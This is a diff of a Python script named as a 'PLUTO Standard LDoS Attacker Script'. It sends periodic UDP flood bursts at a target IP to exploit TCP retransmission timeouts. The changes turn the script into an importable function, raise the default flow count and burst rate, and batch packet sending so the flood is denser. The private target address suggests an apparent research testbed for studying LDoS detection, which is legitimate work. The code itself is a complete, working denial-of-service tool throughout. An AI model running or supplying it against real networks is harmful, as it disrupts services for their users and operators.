@@ -6,7 +6,7 @@ Generates standard Low-Rate DoS (LDoS) attack bursts with fixed period (T) and
 burst duration (L). Exploit TCP RTO vulnerability by flooding UDP bursts periodically.
 
 Usage:
-    python attacker_traffic.py --target 10.0.0.1 --duration 60 --t 1.0 --l 0.1 --flows 72
+    python attacker_traffic.py --target 10.0.0.1 --duration 60 --t 0.8 --l 0.1 --flows 100
 """
 
 import argparse
@@ -20,27 +20,20 @@ VICTIM_IP = "10.0.0.1"
 PKT_SZ    = 1400
 
 
-def main():
-    parser = argparse.ArgumentParser(description="PLUTO Standard LDoS Attacker Script")
-    parser.add_argument("--target",   default=VICTIM_IP, help="Victim target IP (default: 10.0.0.1)")
-    parser.add_argument("--t",        type=float, default=1.0, help="Fixed attack period T in seconds (default: 1.0s)")
-    parser.add_argument("--l",        type=float, default=0.1, help="Fixed burst duration L in seconds (default: 0.1s)")
-    parser.add_argument("--flows",    type=int, default=72, help="Number of attacker UDP ports/flows (default: 72)")
-    parser.add_argument("--duration", type=int, default=60, help="Total attack duration in seconds (default: 60s)")
-    parser.add_argument("--log",      default="/tmp/attacker_fixed.log", help="Log file path (default: /tmp/attacker_fixed.log)")
-    args = parser.parse_args()
-
+def run_fixed_attack(target, flows, duration, t_period=0.8, l_duration=0.1,
+                      log_path="/tmp/attacker_fixed.log"):
+    """Core fixed-rate LDoS burst generator — importable by traffic_generator.py."""
     out_file = None
-    if args.log:
-        log_dir = os.path.dirname(args.log)
+    if log_path:
+        log_dir = os.path.dirname(log_path)
         if log_dir and not os.path.exists(log_dir):
             os.makedirs(log_dir, exist_ok=True)
         try:
-            if os.path.exists(args.log):
-                os.remove(args.log)
+            if os.path.exists(log_path):
+                os.remove(log_path)
         except OSError:
             pass
-        out_file = open(args.log, "w", buffering=1)
+        out_file = open(log_path, "w", buffering=1)
 
     def log_print(msg):
         print(msg)
@@ -49,36 +42,42 @@ def main():
             out_file.write(msg + "\n")
             out_file.flush()
 
-    ports = list(range(9000, 9000 + args.flows))
+    ports = list(range(9000, 9000 + flows))
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    payload = b"\x00" * PKT_SZ
+    port_pool = [random.choice(ports) for _ in range(500)]
 
-    log_print(f"[ATTACKER-FIXED] Standard LDoS Attack -> {args.target}")
-    log_print(f"[ATTACKER-FIXED] Parameters : T={args.t}s | L={args.l}s | Flows={args.flows} | Duration={args.duration}s")
-    log_print(f"[ATTACKER-FIXED] Log File   : {args.log}\n")
+    log_print(f"[ATTACKER-FIXED] Standard LDoS Attack -> {target}")
+    log_print(f"[ATTACKER-FIXED] Parameters : T={t_period}s | L={l_duration}s | Flows={flows} | Duration={duration}s")
+    log_print(f"[ATTACKER-FIXED] Log File   : {log_path}\n")
 
     burst_n = 0
     start_time = time.time()
 
     try:
         while True:
-            if args.duration > 0 and (time.time() - start_time) >= args.duration:
-                log_print(f"[ATTACKER-FIXED] Reached duration limit ({args.duration}s). Stopping attack.")
+            if duration > 0 and (time.time() - start_time) >= duration:
+                log_print(f"[ATTACKER-FIXED] Reached duration limit ({duration}s). Stopping attack.")
                 break
 
             t0 = time.time()
             cnt = 0
-            while (time.time() - t0) < args.l:
+            idx = 0
+            pool_len = len(port_pool)
+            while (time.time() - t0) < l_duration:
                 try:
-                    sock.sendto(b"\x00" * PKT_SZ, (args.target, random.choice(ports)))
-                    cnt += 1
+                    for _ in range(50):
+                        sock.sendto(payload, (target, port_pool[idx]))
+                        idx = (idx + 1) % pool_len
+                    cnt += 50
                 except Exception:
                     pass
 
             burst_n += 1
             dur = time.time() - t0
-            log_print(f"[ATTACKER-FIXED] Burst #{burst_n:2d}: Sent {cnt:5d} UDP flood pkts in {dur:.3f}s (T={args.t}s, L={args.l}s)")
+            log_print(f"[ATTACKER-FIXED] Burst #{burst_n:2d}: Sent {cnt:5d} UDP flood pkts in {dur:.3f}s (T={t_period}s, L={l_duration}s)")
 
-            gap = args.t - dur
+            gap = t_period - dur
             if gap > 0:
                 time.sleep(gap)
     except KeyboardInterrupt:
@@ -88,6 +87,22 @@ def main():
         log_print("[ATTACKER-FIXED] Attack terminated.")
         if out_file:
             out_file.close()
+
+
+def main():
+    parser = argparse.ArgumentParser(description="PLUTO Standard LDoS Attacker Script")
+    parser.add_argument("--target",   default=VICTIM_IP, help="Victim target IP (default: 10.0.0.1)")
+    parser.add_argument("--t",        type=float, default=0.8, help="Fixed attack period T in seconds (default: 0.8s)")
+    parser.add_argument("--l",        type=float, default=0.1, help="Fixed burst duration L in seconds (default: 0.1s)")
+    parser.add_argument("--flows",    type=int, default=100, help="Number of attacker UDP ports/flows (default: 100)")
+    parser.add_argument("--duration", type=int, default=60, help="Total attack duration in seconds (default: 60s)")
+    parser.add_argument("--log",      default="/tmp/attacker_fixed.log", help="Log file path (default: /tmp/attacker_fixed.log)")
+    args = parser.parse_args()
+
+    run_fixed_attack(
+        target=args.target, flows=args.flows, duration=args.duration,
+        t_period=args.t, l_duration=args.l, log_path=args.log,
+    )
 
 
 if __name__ == "__main__":
